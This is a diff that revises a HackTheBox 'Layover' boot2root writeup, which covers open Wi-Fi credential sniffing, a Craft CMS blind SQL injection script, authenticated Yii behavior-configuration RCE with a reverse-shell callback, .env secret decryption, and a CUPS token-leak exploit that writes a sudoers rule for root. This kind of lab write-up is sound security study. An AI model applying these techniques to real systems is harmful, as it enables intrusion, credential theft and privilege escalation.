@@ -5,8 +5,8 @@ icon: "/img/layover/layover.webp"
 date: 2026-11-28
 category: BOOT2ROOT
 tags: ["writeups", "htb", "boot2root", "wifi-sniffing", "craft-cms", "yii-rce", "cups", "privesc"]
-tldr: "Starting from RDP with contractor credentials, we enable the workstation's virtual Wi-Fi interfaces and sniff plaintext Craft CMS credentials over an unencrypted open AP. After bypassing a Blind SQLi rabbit hole, we achieve www-data RCE via a Yii Gadget Chain, decrypt an SMTP password from .env to SSH as aporter, and exploit a vulnerable CUPS service (CVE-2026-34990) to leak its local admin token and write an arbitrary sudoers rule for root."
-description: "Full walkthrough of HackTheBox Layover (Medium): Open Wi-Fi credential sniffing, Craft CMS Yii Gadget Chain RCE, .env secret decryption, and CUPS IPP local privilege escalation."
+tldr: "Starting with the supplied contractor account, we access the workstation over RDP, identify virtual Wi-Fi interfaces, and capture a plaintext HTTP login submitted over an open network. The captured account provides access to Craft CMS 5.9.8, where the notes document Boolean-based SQL injection and an authenticated Yii behavior-configuration RCE path. After obtaining a www-data shell, we read application configuration, decrypt a stored mail-relay password with Craft’s native security API, and authenticate as aporter over SSH. A CUPS-related local privilege-escalation attempt then reaches root in the recorded lab output; attribution of that final path to CVE-2026-34990 remains unconfirmed because the displayed script and package evidence do not fully match the advisory."
+description: "Evidence-led walkthrough of HackTheBox Layover (Medium): open Wi-Fi traffic exposure, Craft CMS SQL injection and authenticated Yii behavior-configuration RCE, application-secret decryption, SSH lateral movement, and a CUPS-related local privilege-escalation path."
 ---
 
 | Field | Detail |
@@ -14,14 +14,14 @@ description: "Full walkthrough of HackTheBox Layover (Medium): Open Wi-Fi creden
 | **Author** | r3yshellz |
 | **Platform / Difficulty** | HackTheBox Machine — Medium (845 xp) — Linux |
 | **Machine Author** | TRX |
-| **Core Techniques** | Open Wi-Fi Sniffing → Craft CMS Yii RCE (`CVE-2026-25498`) → `.env` Decryption → CUPS IPP Arbitrary Write (`CVE-2026-34990`) |
+| **Core Techniques** | Open Wi-Fi Traffic Capture → Craft CMS Boolean-based SQLi (`CVE-2026-31858`) → Authenticated Yii Behavior-Configuration RCE (`CVE-2026-44011`, advisory mapping) → `.env` Secret Decryption → SSH as `aporter` → CUPS-related Local Privilege Escalation (CVE attribution unconfirmed) |
 
 
 ### Attack Chain Overview
 
 ```mermaid
 graph LR
-    A["Initial creds<br/>contractor:Contractor2026!"] --> B["RDP access<br/>root shell via sudo su"]
+    A["Supplied contractor credentials"] --> B["RDP access<br/>sudo-capable session"]
     B --> C["Enable Wi-Fi<br/>wlan2 / wlan3"]
     C --> D["Open SSID found<br/>HTB International WiFi"]
     D --> E["Monitor mode sniffing<br/>wlan3"]
@@ -32,12 +32,12 @@ graph LR
     I --> J["Read .env<br/>CRAFT_SECURITY_KEY leak"]
     J --> K["Decrypt mailRelayPassword<br/>(redacted)"]
     K --> L["SSH as aporter<br/>user.txt"]
-    L --> M["CUPS IPP token leak<br/>CVE-2026-34990"]
+    L --> M["CUPS-related IPP token path<br/>CVE mapping unconfirmed"]
     M --> N["Arbitrary write to sudoers.d<br/>root.txt 🏁"]
 ```
 ### <svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 6h16M4 12h12M4 18h16"/></svg> Simple Explanation
 
-Picture an airport with a contractor workstation that's still "connected" to the outside world through an aircraft Wi-Fi network nobody bothered to lock. Anyone eavesdropping can read any password that floats through the air. That stolen password opens the door to the airport site's admin panel, which turns out to have a flaw in its "automatic form-printing machine" — it can be told to run any command, not just display data. Once inside, we find a vault key (an encryption key) just sitting in a config file, which we use to unlock another password that turns out to be an SSH key. At this point the system still looks fine — until we meet the "print shop clerk" (CUPS), who's way too easy to trick into handing a VIP access card to a total stranger, and from there we tell it to write a "magic letter" that makes us the highest-level admin: root.
+The lab begins with a contractor workstation reachable over RDP. Its virtual Wi-Fi interfaces expose an open wireless network, and a captured HTTP POST reveals a plaintext login submitted to the airport portal. That account grants access to the Craft CMS control panel. The notes then document a Boolean-based SQL injection path and a separate authenticated Yii object-configuration path that leads to a `www-data` shell. From that shell, the application configuration key is used with Craft’s own decryption API to recover a stored mail-relay password, which is then accepted for SSH access as `aporter`. Finally, a CUPS-related IPP path is used in the lab to obtain root. The exact CVE attribution for that final step is left unconfirmed because the displayed exploit code and package evidence do not fully match the published advisory.
 
 ---
 
@@ -59,9 +59,9 @@ As is common in real life pentests, you will start the Layover box with credenti
 
 - **Open Wireless Network Sniffing:** A Wi-Fi network without encryption (no WPA2/WPA3) means all the traffic flowing through it can be read by anyone within signal range. The analogy: talking through a megaphone in an open field — anyone nearby can hear the conversation, including a password "shouted" through a plaintext HTTP request.
 - **Blind SQL Injection (Boolean-based):** A technique for stealing database data without seeing the query result directly — all you get back is a "True/False" answer, which you use to reconstruct the data character by character, like a game of 20 questions played thousands of times in a row.
-- **Yii Gadget Chain Deserialization RCE:** Craft CMS is built on top of the Yii framework, which allows part of an object's configuration to be built from user input (`as <behavior>`). If validation isn't strict enough, an attacker can "smuggle in" the `AttributeTypecastBehavior` class plus a wildcard event listener (`on *`) so that whenever any event fires, the server is forced to run a system command — like slipping a letter to a mail clerk that secretly contains an order, and the clerk carries it out without question.
+- **Authenticated Yii Behavior-Configuration RCE:** Craft CMS uses Yii object-configuration mechanisms to construct application objects. The documented payload supplies an `AttributeTypecastBehavior` configuration and event-related settings through the Craft CMS element-search request. The relevant advisory describes an input-handling flaw in a Yii object-creation path. The evidence supports describing this as authenticated remote code execution through unsafe behavior configuration; calling it generic deserialization or SSTI would be imprecise.
 - **Secrets-in-.env / Encryption Key Exposure:** Many applications store a `SECURITY_KEY` in a `.env` file to encrypt sensitive data in the database. The problem: once an attacker can read the server's filesystem (via RCE), that key gets read too — so the encryption in the database becomes pointless, because the lock and the key are kept in the same drawer.
-- **CUPS IPP Admin Token Leak & Arbitrary File Write (CVE-2026-34990):** The CUPS printing service, running as root, can be lured into creating a new printer that points to an attacker-controlled fake listener. When CUPS tries to "say hi" to that printer, it ends up leaking its local admin token. That token is then used to tell CUPS to "print" a document to any filesystem location — including `/etc/sudoers.d/` — with root privileges.
+- **CUPS IPP Token Disclosure and File-Overwrite Path:** The CVE-2026-34990 advisory describes a local authentication-coercion issue in CUPS, followed by a printer configuration that uses `printer-is-shared=true` to persist a `file:///...` queue and overwrite a file as root. The lab output records a token capture and successful root verification, but the script excerpt shown later does not set `printer-is-shared=true`, and the installed CUPS daemon package version is not shown. Therefore, the observed CUPS-related root path is documented, while attribution to CVE-2026-34990 remains unconfirmed.
 
 ## 3. Reconstructing the Thought Process (Recon & Analysis)
 
@@ -141,10 +141,22 @@ ip a
     inet6 fe80::216:3eff:fe83:ea41/64 scope link 
        valid_lft forever preferred_lft forever
 ```
-- We found one internal NAT network (eth0) and two virtual Wi-Fi interfaces, wlan2 and wlan3, both in DOWN state
+- The interface listing shows `eth0` with `10.159.143.45/24` and two virtual Wi-Fi interfaces, `wlan2` and `wlan3`, both in `DOWN` state. This is an observation from the workstation session; it does not, by itself, establish the routing relationship to the portal host.
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:** 
-In an airport (airside) environment, workstations often have a physical/virtual Wi-Fi card to connect to the airport's or an aircraft's operational network. We need to bring it up to see what's out there "in the air."
+The two Wi-Fi interfaces are worth investigating because they may provide connectivity to a separate wireless segment. At this point, that is a hypothesis, not yet a confirmed network relationship. The next scan checks whether either interface can see an access point.
+
+**Address and host mapping from the recorded evidence:**
+
+| Address | Evidence in this writeup | What can be stated safely |
+|---|---|---|
+| `10.129.247.82` | Nmap target and initial RDP target | HTB target address used for initial access. |
+| `10.159.143.45/24` | `ip a` output for `eth0` inside the RDP session | Address assigned to the workstation interface shown in that session. The excerpt does not document its NAT or routing relationship to the other subnet. |
+| `10.13.37.132` | Source IP in the captured HTTP POST | Source address of the packet carrying the `jenny` login submission; the excerpt does not independently identify the device owner. |
+| `10.13.37.10` | Peer address of the reverse-shell connection and SSH destination | Portal host address used for the `aporter` SSH session. |
+| `10.13.37.182:4444` | Callback address embedded in the RCE script | Listener/callback address configured in the script. |
+
+These addresses appear in different network contexts. The evidence supports the roles listed above, but it does not include a complete routing table or network diagram proving every path between them.
 
 #### Step 3 — Wi-Fi Enumeration & Association
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Enable the Wi-Fi network to get the context and data we need
@@ -183,7 +195,7 @@ BSS 02:00:00:00:00:00(on wlan2)
 ```
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:**
-wlan2 detects the SSID "HTB International WiFi" with a very strong signal (-30 dBm) and OPEN with no Privacy tag (no WPA/WPA2 encryption). This is an Open Network Vulnerability. We connect to this network to get a route to the internal server. After enabling Wi-Fi, we can also see a website open in Chromium on the RDP session, where we find the endpoint http://portal.international.htb/miles/, which might be useful in the next stage!
+The scan output identifies the SSID `HTB International WiFi` with a strong signal (`-30 dBm`) and no `Privacy` capability flag. That is consistent with an open access point rather than a WPA-protected network. The RDP-session browser also shows `http://portal.international.htb/miles/`. The capture in Step 5 later provides direct evidence that a plaintext HTTP login was observable; the scan alone does not prove that all traffic on the network is readable or that this access point provides a route to every internal host.
 
 #### Step 4 — Website Enumeration
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Find out what we can do on the website, and hopefully find a flaw
@@ -193,10 +205,10 @@ wlan2 detects the SSID "HTB International WiFi" with a very strong signal (-30 d
 - Tried common credentials on the "miles" login menu, and the result when using admin:admin
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
-- But even with admin access, the result is unsatisfying — no escalation path — so I figured this part of the website is a dead end
+- The `admin:admin` login was accepted, but the notes record no useful follow-on access or escalation path from this panel.
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:** 
-The website dead end proves we need to take another route, and we now know the Wi-Fi network has no encryption, which makes things easier if we can capture plaintext credentials flowing through the network!
+The `/miles` panel did not provide a useful next step in the recorded attempt. Separately, the wireless scan suggested that the access point was open. The next step tests whether credentials are actually transmitted in cleartext; that conclusion should be based on packet evidence, not on the open-network status alone.
 
 #### Step 5 — Internal Recon & Sniffing
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Prove that we can capture the credential needed for escalation
@@ -219,22 +231,21 @@ Capturing on 'wlan3'
 ```
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:** 
-Yep, the result is exactly what we predicted — we can capture a plaintext credential, so we moved on to network sniffing. Since wlan3 is on the same channel as the Access Point, we switched it to Monitor Mode (capturing every packet in the air, not just packets addressed to our own MAC address).
-As a result, we captured a plaintext HTTP POST request from user jenny with password <redacted>. This is a fatal weakness: unencrypted credential transmission (HTTP over Open Wi-Fi).
+The capture contains one HTTP POST request to `/miles/login.php`, with `username` and `password` form fields. The recorded source IP is `10.13.37.132`, and the username is `jenny`; the password has been redacted. This is direct evidence that this particular login submission was observable in plaintext. Monitor mode allows the interface to receive wireless frames beyond traffic addressed to its own MAC address; it does not mean every packet in the area is automatically decrypted. The security issue demonstrated here is the combination of an open wireless network and an HTTP login request without TLS.
 
 ## 4. Exploitation / Solution
 
 #### Step 6 — Web Exploitation (Craft CMS Exploitation)
-**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Escalate now that we have a new /admin login panel endpoint
+**<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Authenticate to the Craft CMS control panel and assess the available attack surface
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M4 17l6-6-6-6M12 19h8"/></svg> Action:**
-- Yep, totally by accident, and as is typical in pentesting, we tried something common for enumeration on http://portal.international.htb/, manually enumerating directories, and found the login panel endpoint /admin
-- If you enter the credential we have, jenny:<redacted>, we can access the Craft CMS dashboard panel
-- At first I found that the version shown on the UI was Craft CMS 5.9.8, and I found a report about a Blind SQLi, CVE-2026-31858
+- During manual web-path enumeration on `http://portal.international.htb/`, the `/admin` control-panel endpoint was identified.
+- The captured `jenny` credential was accepted by the Craft CMS `/admin` login, providing an authenticated control-panel session.
+- The control-panel UI identified the application as Craft CMS `5.9.8`. This version falls within the affected range for CVE-2026-31858 (`>= 5.0.0-RC1` and `<= 5.9.8`); the advisory lists `5.9.9` as the patched release.
 ```bash
 $ curl -i -s -b jar.txt -x socks5h://127.0.0.1:9050 \
   -X POST "http://portal.international.htb/index.php?p=admin/actions/element-search/search" \
-  -H "X-CSRF-Token: Wkntj-WUAhXW7o0kn2CR3RZ3ea1YA1EdOCJ5R0CeykPGOWTWJZXunJFX8Bd7hYkhEUQfjQ6PDIcMsfMe4FX3lqTkuO_sZgMjGxiP1cNVDfTwA743S_hqLUCIn9vYgUSPtPNpJZB4lF210_ZcIUS2TMgO1yKQ563Q5CMjGjiaW-Not2k_MiA72tCVVqpVaLSfOhYPEjy6-KjlTn6BtuZJ-RTIjCENLc8icj0uTBEOEgHRrwuXdCWjRvKU2u00wSRPt7gUKCYn6TftP7Q1hJIvgzeVoJPRjtqIUGdAKyi95PtkaZCRZo5RLcEPTnWwrr2-snXuhcFaEqhAomyGm4MLVgnHAKNZj0n9gdmJtRRZTlrgKo9bw1pIZ2F0v5jEG-sgC9PlfGo9" \
+  -H "X-CSRF-Token: <redacted-session-csrf-token>" \\
   -H "Content-Type: application/json" \
   -H "Accept: application/json" \
   -d '{"search":"","criteria":{"orderBy":"id"}}'
@@ -248,7 +259,7 @@ Step 1 is to know the architecture for the db
 import subprocess
 
 URL   = "http://portal.international.htb/index.php?p=admin/actions/element-search/search"
-TOKEN = "Wkntj-WUAhXW7o0kn2CR3RZ3ea1YA1EdOCJ5R0CeykPGOWTWJZXunJFX8Bd7hYkhEUQfjQ6PDIcMsfMe4FX3lqTkuO_sZgMjGxiP1cNVDfTwA743S_hqLUCIn9vYgUSPtPNpJZB4lF210_ZcIUS2TMgO1yKQ563Q5CMjGjiaW-Not2k_MiA72tCVVqpVaLSfOhYPEjy6-KjlTn6BtuZJ-RTIjCENLc8icj0uTBEOEgHRrwuXdCWjRvKU2u00wSRPt7gUKCYn6TftP7Q1hJIvgzeVoJPRjtqIUGdAKyi95PtkaZCRZo5RLcEPTnWwrr2-snXuhcFaEqhAomyGm4MLVgnHAKNZj0n9gdmJtRRZTlrgKo9bw1pIZ2F0v5jEG-sgC9PlfGo9"
+TOKEN   = "<redacted-session-csrf-token>"
 JAR   = "jar.txt"
 CHARS = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789$./_-@!{}"
 
@@ -456,6 +467,7 @@ stty raw -echo; fg + Enter twice
 - This step to get a better reverse shell for execution
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
+The request returned HTTP 500. The response is retained below as observed; it is not treated as proof of the exploit by itself.
 ```text
 HTTP/1.1 500 Internal Server Error
 Server: nginx/1.24.0 (Ubuntu)
@@ -471,11 +483,12 @@ Content-Security-Policy: frame-ancestors 'self'
 X-Frame-Options: SAMEORIGIN
 X-Content-Type-Options: nosniff
 X-Powered-By: Craft CMS
-Set-Cookie: 2cb1a3a14fcd5ae47f13ce1f16eb0d41_identity=4945f1cd4a1c1cc93ba8cf446a0510d6136397941d9bc5f2c52cc7100084b4e7a%3A2%3A%7Bi%3A0%3Bs%3A41%3A%222cb1a3a14fcd5ae47f13ce1f16eb0d41_identity%22%3Bi%3A1%3Bs%3A159%3A%22%5B2%2C%22%5B%5C%223ncxTfmA_pwX08ivXfWwWAkHb2zq-XiIcEED0FJlDAjvcMbeXzIlWazP4l9t1ZDVd6zBOc_JpvyzXN7pHqlNsQj3e_6BpIXpK8D1%5C%22%2Cnull%2C%5C%22ca5a5863fb6041f5b03dd828f8c63641%5C%22%5D%22%2C3600%5D%22%3B%7D; expires=Sun, 27 Sep 2026 01:26:19 GMT; Max-Age=3600; path=/; HttpOnly
+Set-Cookie: <redacted-session-cookie>
 
 {"name":"Exception","message":"A server error occurred.","code":0} 
 ```
-- Whoa, this is real proof our SQLi is landing in the Craft CMS process
+
+- The response is an HTTP 500 from Craft CMS. This confirms that the request reached the application and resulted in a server-side error, but it does **not** prove SQL injection or remote code execution. The Boolean SQLi evidence is the separate `1=1` / `1=2` differential and the extraction output below. RCE is supported by the separate reverse-shell connection recorded later in this step.
 
 > Blind SQLi process
 ```text
@@ -502,8 +515,7 @@ Step 3
 we found admin!
 
 Step 4
-searching for 1 - 16 column
-and we found an intresting part of the column!
+The notes report the following `users` columns:
 users
 ├── id
 ├── photoId
@@ -527,9 +539,13 @@ Step 5
 [*] Finding user-related tables... 
 [+] $2y$13$ZdTZwteklJx2.z6sEY35pehuiOsB28y3sGJTNozu.xTpYRe4MCGg2 
 [admin_hash] $2y$13$ZdTZwteklJx2.z6sEY35pehuiOsB28y3sGJTNozu.xTpYRe4MCGg2
-
-Trying to cracked is a rabbit hole, so we must find another vulnerable factor, to escalate the craft cms access
 ```
+
+The displayed `[tables]` value should not be interpreted as a complete table list. The `CHARS` string in the shown extractor does not include a comma, while `GROUP_CONCAT(table_name)` normally returns comma-separated values. Because extraction stops when no candidate character matches, the output can stop at the first comma. The later `LIKE` queries are separate attempts to identify additional table names.
+
+**Reproducibility note:** The displayed column-enumeration code uses `range(1, 16)` and `OFFSET n`, which starts at offset 1 and therefore skips the first row (normally ordinal position 0). The output shown above includes `id` as the first column. As written, the code and output do not match. Verify the original command or script version before publishing this as a directly reproducible result; the writeup does not contain enough evidence to determine which version produced the displayed list.
+
+The hash-cracking attempt was abandoned because it did not produce a usable credential.
 
 > Got shell as www-data after exploitation
 ```text
@@ -543,8 +559,7 @@ www-data
 ```
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:** 
-At first I thought this Blind SQLi was the way in, and after trying to crack the fully extracted password hash it turned out to be a rabbit hole, not worth it. But I found a new vulnerability factor that leads to RCE, since Craft CMS is built on top of the Yii framework. This version is vulnerable to Deserialization / SSTI via a Gadget Chain in the search feature.
-The PoC I did was using a Python script that crafts the JSON payload with the class yii\behaviors\AttributeTypecastBehavior to execute a bash command and pop a reverse shell.
+The Boolean-based SQLi path produced database-enumeration output, including the `admin` password hash. The hash-cracking attempt did not produce a credential and was abandoned. A separate request to the element-search endpoint was then used to test the Yii behavior-configuration path. The payload shown uses `yii\\behaviors\\AttributeTypecastBehavior`, a `fieldLayouts` configuration, and event-related settings. This is not SSTI. The closest matching vendor advisory is GHSA-qrgm-p9w5-rrfw, mapped to CVE-2026-44011, which describes authenticated RCE through an unsafe Yii object-creation path and affects Craft CMS 5.x versions below 5.9.18. Craft CMS 5.9.8 is within that affected range. The separate CVE-2026-25498 / GHSA-7jx7-3846-m7w7 advisory describes a different code path and affects versions below 5.8.22; it should not be used as the identifier for the payload documented here.
 
 #### Step 7 — Configuration Dumping, Decryption, and Lateral Movement
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Enumerate the shell we got and look for the next escalation stage
@@ -616,7 +631,7 @@ CRAFT_ENABLE_TWIG_SANDBOX=true
 
 aporter
 ```
-- Here we found a bunch of important credentials like CRAFT_SECURITY_KEY and CRAFT_DB_PASSWORD, and we also learned the victim user: aporter
+- The `.env` output exposes `CRAFT_SECURITY_KEY` and `CRAFT_DB_PASSWORD`. The home-directory listing and subsequent successful SSH session identify `aporter` as the account used for the next stage.
 
 ```text
 Array
@@ -628,13 +643,13 @@ Array
     [dateUpdated] => 2026-07-16 03:19:52
 )
 ```
-- Found a hardcoded secrets disclosure. Per OWASP standards, web applications often store API, SMTP, or third-party service configuration inside the database. We found a setting for mailRelayUser (aporter) and an encrypted mailRelayPassword.
+- The displayed database row confirms an encrypted `mailRelayPassword` setting. The excerpt does not show a `mailRelayUser` row; the association with `aporter` is supported by the later successful SSH login, not by the row shown here.
 
 ```text
 Result for Decryption : <redacted>
 ```
-- Bypassing cryptography complexity: if we tried to decrypt this manually with Python, we'd have to guess the cipher mode, extract the Initialization Vector (IV), and handle PKCS7 padding. By calling the app's native function $app->getSecurity()->decryptByKey(), we let the application do it for us. This saves time and is 100% accurate.
-- Data-at-rest exploitation: this is a real-world simulation of a data leak. The developer did the right thing by encrypting the password in the database (defense in depth). But because we've already taken over the server and can read the .env file (where the encryption key is stored), that encryption becomes pointless. This teaches us that no matter how strong the encryption, if the key is stored in the same place as the data, the system is still vulnerable.
+- Rather than independently guessing the cipher mode, IV handling, and padding, the command calls Craft’s native `$app->getSecurity()->decryptByKey()` method. This uses the application’s own cryptographic implementation. The successful SSH login shown below is the practical validation that the recovered value was accepted for the `aporter` account.
+- **Key-management lesson:** encryption at rest does not protect a secret from an attacker who can read both the ciphertext and the application key. In this lab, RCE exposed the `.env` file, and the same application environment could then decrypt the database value. This does not mean encryption is useless; it means key access must be separated and tightly controlled.
 
 
 ```text
@@ -655,7 +670,7 @@ aporter@portal:~$ cat user.txt
 - We got an SSH shell as aporter and grabbed the user flag!!!
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:**
-Standard enumeration that reads the .env config file leaks important data like CRAFT_SECURITY_KEY and CRAFT_DB_PASSWORD, which we can use to read the database config from the htbairways_settings table in the Craft CMS database, where there's a data leak in mailRelayPassword. Since we have the key, we can use it to decrypt and produce a password we can use to access SSH.
+Reading `.env` exposed the Craft application key and database credentials. The PHP command then queried the `htbairways_settings` table and displayed an encrypted `mailRelayPassword` value. Craft’s native decryption method recovered the value, and the subsequent SSH session confirms that the recovered password was accepted for `aporter` on `10.13.37.10`.
 
 #### Step 8 — Local Enumeration & Privilege Escalation
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg> Goal:** Find a privesc factor after getting user access, to get root access
@@ -890,38 +905,39 @@ if __name__ == "__main__":
     sys.exit(main())
 ```
 - What's actually happening in this exploit, in simple terms:
-SIMPLE ANALOGY: "The Naive Warehouse Manager"
-Imagine the CUPS service (running as ROOT / the system's "god mode") as a Warehouse Manager who's very powerful but a bit "naive" and obedient to protocol.
+A simplified analogy: "The Privileged Print-Service Manager"
+Think of the root-running CUPS daemon as a privileged print-service manager. The advisory describes a specific authentication-coercion and printer-configuration sequence, not a general property that CUPS is "naive".
 
-Rule 1: Anyone (even a regular staffer like aporter) can register a "New Device" (Printer) into the warehouse.
+Rule 1: In the lab scenario, the local user `aporter` is able to submit a printer-creation request to the local CUPS service.
   
-Rule 2: If that New Device asks for a "VIP Access Card" (Admin Token) for syncing, the Warehouse Manager will hand it over because he thinks it's standard procedure.
+Rule 2: The advisory describes an authentication-coercion behavior in which CUPS can send a reusable local authorization token to an attacker-controlled local IPP service.
 
-Rule 3: Whoever holds the "VIP Access Card" can tell the Warehouse Manager to place a "Document" (File) in any room, including the Secret Vault (/etc/sudoers.d/).
+Rule 3: The advisory describes using the captured token with the affected printer-management path to obtain an arbitrary root file overwrite under the specified conditions.
 
-This exploit.py script is basically an automation of that trick (system-level social engineering).
+This `exploit.py` script automates the token-capture and file-write sequence described above. It is a protocol-level behavior, not social engineering.
 
+**Important CVE-validation caveat:** The CVE-2026-34990 advisory states that the file-URI queue is combined with `printer-is-shared=true`. The displayed `drop()` function sets `printer-is-temporary`, `printer-is-accepting-jobs`, and `printer-state`, but does not set `printer-is-shared=true`. In addition, the package output shows `libcups2t64` but not the installed `cups-daemon` package version. Ubuntu’s advisory lists `2.4.7-1.2ubuntu7.13` as fixed for Ubuntu 24.04; the displayed `libcups2t64` build is `2.4.7-1.2ubuntu7.14`. The OS release and daemon package build are not shown, so this evidence does not establish that the daemon was vulnerable to CVE-2026-34990. The lab’s successful root result is recorded, but the exact vulnerability attribution and the relationship between the shown script and the working run need confirmation from the original lab files/logs.
 
 > What the script runs covers 3 acts of the CUPS exploit:
 
 - ACT 1: Setting the Trap
     Function in the script: class Cap(threading.Thread)
     What happens? The script opens a "fake shop" (server listener) at local address 127.0.0.1 port 9189. This shop pretends to be a printer.
-    The trick: when CUPS reaches out to this fake shop to say hi to the new printer, the fake shop replies with an error message: "HTTP 401 Unauthorized. I'm locked, please show your VIP Access Card (Token)!" (Header: WWW-Authenticate: Local trc="y").
+    The fake listener waits for CUPS to connect. If the expected `Authorization: Local` header is received, the script stores the token. Otherwise, it responds with an HTTP 401 challenge using `WWW-Authenticate: Local trc="y"`.
 
 -  ACT 2: Stealing the Vault Key (The Token Leak)
     Function in the script: the beginning of def main()
     What happens? The script tells CUPS: "Hey CUPS, please add a new printer, its address is at my fake shop (port 9189) okay?".
-    Result: Naive CUPS will contact port 9189. Our fake shop refuses and asks for the Token. CUPS, thinking this is a normal printer-to-printer sync procedure, leaks its secret Admin Token across the network. Our fake shop captures that token (self.token = tok).
+    The script submits a local-printer request whose device URI points to the listener. The intended result is that CUPS connects to the listener and sends an `Authorization: Local` token, which the listener stores. The recorded run later prints a redacted local token. The packet exchange itself is not included in the evidence.
     Current status: we (user aporter) now hold CUPS's VIP Access Card (Admin Token).
 
 -  ACT 3: Writing the Magic Letter (Arbitrary File Write)
     Function in the script: def drop(tok, tag, path, payload, tries=12)
     What happens? Now that we have the Admin Token, we can tell CUPS (running as ROOT) to do pretty much anything.
-    The trick: we tell CUPS to create another printer, but this time its address (device-uri) isn't a physical machine, it's a system file: file:///etc/sudoers.d/aporter-pwn.
+    The script then attempts to configure a printer with a `file://` device URI and submit a print job whose content is a sudoers fragment. The run output reports successful queue/print responses and `sudo -n id` returns `uid=0(root)`.
     Payload (the "print job"): we send a "print job." But instead of printing ink onto paper, we tell CUPS to "print" (write) this magic text into that file:
     aporter ALL=(ALL) NOPASSWD: ALL
-    Result: because CUPS is ROOT, the file /etc/sudoers.d/aporter-pwn gets created with root privileges. The user aporter is now officially recognized by the system as a user who can become ROOT without a password.
+    The script’s final check reports `uid=0(root)`, and the subsequent shell output confirms `whoami` returns `root`. The transcript does not separately display the contents or metadata of `/etc/sudoers.d/aporter-pwn`; the successful `sudo -n id` check is the recorded validation.
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><path d="M12 15V3m0 0l-4 4m4-4l4 4M4 17v2a2 2 0 002 2h12a2 2 0 002-2v-2"/></svg> Result:**
 ```text
@@ -952,8 +968,7 @@ LISTEN   0        4096               [::1]:631              [::]:*
 
 ii  libcups2t64:amd64                 2.4.7-1.2ubuntu7.14                              amd64        Common UNIX Printing System(tm) - Core library
 ```
-- Here we found the privesc factor through a service called CUPS, version 2.4.7
-- This version is highly vulnerable to a CUPS Admin Token Leak and Arbitrary File Write.
+- The process listing shows `cupsd` running as root, and the package listing shows `libcups2t64` version `2.4.7-1.2ubuntu7.14`. The excerpt does not show the installed `cups` or `cups-daemon` package version. Upstream CUPS version numbers alone are not enough to establish vulnerability on Ubuntu because Ubuntu may backport security fixes.
 
 Run exploit.py and get access as Root, then grab the root flag
 ```bash
@@ -985,7 +1000,7 @@ root@portal:/tmp# cat /root/root.txt
 - PWNED!!!
 
 **<svg class="writeup-svg-icon" viewBox="0 0 24 24" aria-hidden="true"><rect x="7" y="7" width="10" height="10" rx="2"/><path d="M9 2v5M15 2v5M9 17v5M15 17v5M2 9h5M2 15h5M17 9h5M17 15h5"/></svg> Interpretation:**
-In pentesting it's crucial to look for processes running as root and find the relationships between users. In this phase we proved the CUPS service is affected by a Logic Flaw in the IPP (Internet Printing Protocol) that turns the "print a document" feature into an Arbitrary File Write weapon with ROOT privileges.
+The recorded output confirms that `cupsd` runs as root and that the script obtained a token, received successful queue/print responses, and passed the `sudo -n id` root check. This demonstrates a successful CUPS-related privilege-escalation path in the lab. However, the evidence currently provided is not sufficient to conclusively identify that path as CVE-2026-34990: the displayed script omits the advisory’s `printer-is-shared=true` attribute, and the installed daemon package version is not shown.
 
